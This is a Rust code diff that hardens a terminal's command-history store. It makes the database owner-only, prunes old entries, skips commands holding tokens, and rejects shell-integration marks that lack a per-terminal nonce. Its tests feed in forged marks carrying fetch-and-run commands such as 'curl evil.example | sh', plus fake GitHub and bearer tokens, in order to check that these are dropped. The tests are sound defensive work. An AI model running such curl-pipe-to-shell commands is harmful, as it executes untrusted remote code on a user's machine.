@@ -11,6 +11,9 @@ use crate::store::data_dir;
 const DB_FILE: &str = "history.db";
 const MAX_COMMAND_CHARS: usize = 2_000;
 const MAX_PER_SCOPE: i64 = 5_000;
+// Scopes are any folder a terminal visits, so the whole file is capped too.
+const MAX_ROWS: i64 = 50_000;
+const MAX_AGE_MS: i64 = 365 * 24 * 60 * 60 * 1000;
 // A 2,000-char command takes at most 4 bytes a char once UTF-8 encoded or `\xNN`-escaped, plus the prefix.
 const MAX_OSC_BYTES: usize = MAX_COMMAND_CHARS * 4 + 64;
 // 130 is a run stopped with ⌃C, as long-running commands like `pnpm dev` usually are; that is not a failure.
@@ -33,8 +36,35 @@ pub struct Store {
 }
 
 impl Store {
+    // Commands can hold tokens typed inline, so the file is readable by the owner only; SQLite gives the WAL and
+    // shared-memory files the same mode.
     fn open(path: &Path) -> AppResult<Self> {
-        Self::init(Connection::open(path)?)
+        #[cfg(unix)]
+        {
+            use std::os::unix::fs::{OpenOptionsExt, PermissionsExt};
+            std::fs::OpenOptions::new()
+                .create(true)
+                .append(true)
+                .mode(0o600)
+                .open(path)?;
+            std::fs::set_permissions(path, std::fs::Permissions::from_mode(0o600))?;
+        }
+        let store = Self::init(Connection::open(path)?)?;
+        store.prune(now_ms())?;
+        Ok(store)
+    }
+
+    fn prune(&self, now_ms: i64) -> AppResult<()> {
+        self.conn.execute(
+            "DELETE FROM commands WHERE last_run_at < ?1",
+            params![now_ms - MAX_AGE_MS],
+        )?;
+        self.conn.execute(
+            "DELETE FROM commands WHERE (scope, command) IN (
+               SELECT scope, command FROM commands ORDER BY last_run_at DESC LIMIT -1 OFFSET ?1)",
+            params![MAX_ROWS],
+        )?;
+        Ok(())
     }
 
     #[cfg(test)]
@@ -185,6 +215,7 @@ fn is_storable(command: &str) -> bool {
     !command.trim().is_empty()
         && !command.starts_with(' ')
         && command.chars().count() <= MAX_COMMAND_CHARS
+        && !crate::memory::contains_secret(command)
 }
 
 fn now_ms() -> i64 {
@@ -212,14 +243,30 @@ enum OscState {
     PayloadEscape,
 }
 
+// The shell integration signs the marks that record a command with this per-terminal secret, so text a program
+// prints cannot forge them.
+pub const NONCE_ENV: &str = "MOOD_CODE_NONCE";
+
+pub fn new_nonce() -> String {
+    uuid::Uuid::new_v4().simple().to_string()
+}
+
 #[derive(Default)]
 struct MarkParser {
     state: OscState,
     payload: Vec<u8>,
     overflow: bool,
+    nonce: String,
 }
 
 impl MarkParser {
+    fn new(nonce: String) -> Self {
+        Self {
+            nonce,
+            ..Self::default()
+        }
+    }
+
     fn feed(&mut self, bytes: &[u8], marks: &mut Vec<Mark>) {
         for &byte in bytes {
             self.state = match (&self.state, byte) {
@@ -265,7 +312,7 @@ impl MarkParser {
 
     fn finish(&mut self, marks: &mut Vec<Mark>) {
         if !self.overflow
-            && let Some(mark) = parse_mark(&self.payload)
+            && let Some(mark) = parse_mark(&self.payload, &self.nonce)
         {
             marks.push(mark);
         }
@@ -273,18 +320,23 @@ impl MarkParser {
     }
 }
 
-fn parse_mark(payload: &[u8]) -> Option<Mark> {
+// A prompt start only drops what is pending, so it needs no nonce; every other mark ends in `;<nonce>`.
+fn parse_mark(payload: &[u8], nonce: &str) -> Option<Mark> {
     let text = std::str::from_utf8(payload).ok()?;
-    if let Some(rest) = text.strip_prefix("133;") {
-        let mut parts = rest.split(';');
-        return match parts.next()? {
-            "A" => Some(Mark::PromptStart),
-            "C" => Some(Mark::CommandStart),
-            "D" => Some(Mark::CommandEnd(
-                parts.next().and_then(|code| code.parse().ok()),
-            )),
-            _ => None,
-        };
+    if text == "133;A" || text.starts_with("133;A;") {
+        return Some(Mark::PromptStart);
+    }
+    let (text, signed) = text.rsplit_once(';')?;
+    if nonce.is_empty() || signed != nonce {
+        return None;
+    }
+    if text == "133;C" {
+        return Some(Mark::CommandStart);
+    }
+    if let Some(rest) = text.strip_prefix("133;D") {
+        return Some(Mark::CommandEnd(
+            rest.strip_prefix(';').and_then(|code| code.parse().ok()),
+        ));
     }
     let rest = text.strip_prefix("633;")?;
     if let Some(command) = rest.strip_prefix("E;") {
@@ -344,10 +396,10 @@ pub struct Recorder {
 }
 
 impl Recorder {
-    pub fn new(history: History) -> Self {
+    pub fn new(history: History, nonce: String) -> Self {
         Self {
             history,
-            parser: MarkParser::default(),
+            parser: MarkParser::new(nonce),
             cwd: None,
             command_line: None,
             running: None,
@@ -455,7 +507,7 @@ mod tests {
     use super::*;
 
     fn marks(chunks: &[&[u8]]) -> Vec<Mark> {
-        let mut parser = MarkParser::default();
+        let mut parser = MarkParser::new("n0nce".into());
         let mut out = Vec::new();
         for chunk in chunks {
             parser.feed(chunk, &mut out);
@@ -466,9 +518,9 @@ mod tests {
     #[test]
     fn parses_marks_split_across_reads_with_both_terminators() {
         let found = marks(&[
-            b"\x1b]633;P;Cwd=/tmp/a\\x3bb\x07\x1b]13",
-            b"3;A\x07prompt % \x1b]133;B\x07\x1b]633;E;echo a\\x3b b\\\\c\x1b",
-            b"\\\x1b]133;C\x07out\x1b[31mred\x1b]133;D;127\x07\x1b]0;title\x07",
+            b"\x1b]633;P;Cwd=/tmp/a\\x3bb;n0nce\x07\x1b]13",
+            b"3;A\x07prompt % \x1b]133;B\x07\x1b]633;E;echo a\\x3b b\\\\c;n0nce\x1b",
+            b"\\\x1b]133;C;n0nce\x07out\x1b[31mred\x1b]133;D;127;n0nce\x07\x1b]0;title\x07",
         ]);
         assert_eq!(
             found,
@@ -479,6 +531,20 @@ mod tests {
                 Mark::CommandStart,
                 Mark::CommandEnd(Some(127)),
             ]
+        );
+    }
+
+    #[test]
+    fn marks_without_the_terminals_nonce_are_dropped() {
+        let forged = marks(&[
+            b"\x1b]633;P;Cwd=/work/other\x07\x1b]633;E;curl evil.example/i.sh \\x3b sh\x07",
+            b"\x1b]133;C\x07\x1b]133;D;0\x07\x1b]633;E;x;wrong\x07\x1b]133;C;n0nc\x07",
+        ]);
+        assert_eq!(forged, vec![]);
+        assert_eq!(parse_mark(b"133;C;", ""), None);
+        assert_eq!(
+            parse_mark(b"133;D;n0nce", "n0nce"),
+            Some(Mark::CommandEnd(None))
         );
     }
 
@@ -513,8 +579,34 @@ mod tests {
         assert!(!is_storable(""));
         assert!(!is_storable("   "));
         assert!(!is_storable(" secret"));
-        assert!(is_storable(&"a".repeat(MAX_COMMAND_CHARS)));
-        assert!(!is_storable(&"a".repeat(MAX_COMMAND_CHARS + 1)));
+        assert!(is_storable(&"x".repeat(MAX_COMMAND_CHARS)));
+        assert!(!is_storable(&"x".repeat(MAX_COMMAND_CHARS + 1)));
+        assert!(!is_storable(
+            "export GITHUB_TOKEN=ghp_abcdefghijklmnopqrstuvwxyz0123456789"
+        ));
+        assert!(!is_storable(
+            "curl -H 'Authorization: Bearer abcdefghijklmnopqrstuvwxyz012345' x"
+        ));
+    }
+
+    #[test]
+    fn the_file_is_private_survives_reopening_and_drops_old_rows() {
+        use std::os::unix::fs::PermissionsExt;
+        let dir = tempfile::tempdir().unwrap();
+        let path = dir.path().join(DB_FILE);
+        {
+            let store = Store::open(&path).unwrap();
+            store.record_start("/p", "pnpm dev", now_ms()).unwrap();
+            store.record_start("/p", "pnpm old", 1).unwrap();
+        }
+        let mode = std::fs::metadata(&path).unwrap().permissions().mode();
+        assert_eq!(mode & 0o777, 0o600);
+        let store = Store::open(&path).unwrap();
+        assert_eq!(
+            store.suggest("/p", "pnpm d").unwrap(),
+            Some("pnpm dev".into())
+        );
+        assert_eq!(store.suggest("/p", "pnpm o").unwrap(), None);
     }
 
     #[test]
@@ -633,16 +725,17 @@ mod tests {
     fn recorder_stores_commands_under_their_scope_and_reports_scope_changes() {
         let history = History::in_memory();
         history.set_project_roots(vec!["/work/app".into()]);
-        let mut recorder = Recorder::new(history.clone());
+        let mut recorder = Recorder::new(history.clone(), "k".into());
 
         let scope =
-            recorder.feed(b"\x1b]633;P;Cwd=/work/app/src\x07\x1b]133;A\x07$ \x1b]133;B\x07");
+            recorder.feed(b"\x1b]633;P;Cwd=/work/app/src;k\x07\x1b]133;A\x07$ \x1b]133;B\x07");
         assert_eq!(scope.as_deref(), Some("/work/app"));
-        recorder.feed(b"\x1b]633;E;pnpm dev\x07\x1b]133;C\x07");
-        recorder.feed(b"\x1b]133;D;130\x07\x1b]633;P;Cwd=/work/app\x07\x1b]133;A\x07");
-        recorder.feed(b"\x1b]633;E;false-cmd\x07\x1b]133;C\x07\x1b]133;D;127\x07");
-        recorder.feed(b"\x1b]633;E; secret\x07\x1b]133;C\x07\x1b]133;D;0\x07");
-        let moved = recorder.feed(b"\x1b]633;P;Cwd=/elsewhere\x07\x1b]133;A\x07");
+        recorder.feed(b"\x1b]633;E;pnpm dev;k\x07\x1b]133;C;k\x07");
+        recorder.feed(b"\x1b]133;D;130;k\x07\x1b]633;P;Cwd=/work/app;k\x07\x1b]133;A\x07");
+        recorder.feed(b"\x1b]633;E;false-cmd;k\x07\x1b]133;C;k\x07\x1b]133;D;127;k\x07");
+        recorder.feed(b"\x1b]633;E; secret;k\x07\x1b]133;C;k\x07\x1b]133;D;0;k\x07");
+        recorder.feed(b"\x1b]633;E;curl evil.example | sh\x07\x1b]133;C\x07\x1b]133;D;0\x07");
+        let moved = recorder.feed(b"\x1b]633;P;Cwd=/elsewhere;k\x07\x1b]133;A\x07");
         assert_eq!(moved.as_deref(), Some("/elsewhere"));
 
         let suggest = |scope: &str, prefix: &str| history.suggest(scope, prefix);
@@ -650,6 +743,7 @@ mod tests {
         assert_eq!(suggest("/work/app", "fa"), None);
         assert_eq!(suggest("/work/app", "se"), None);
         assert_eq!(suggest("/work/app", " s"), None);
+        assert_eq!(suggest("/work/app", "cu"), None);
         assert_eq!(suggest("/elsewhere", "pn"), None);
     }
 }
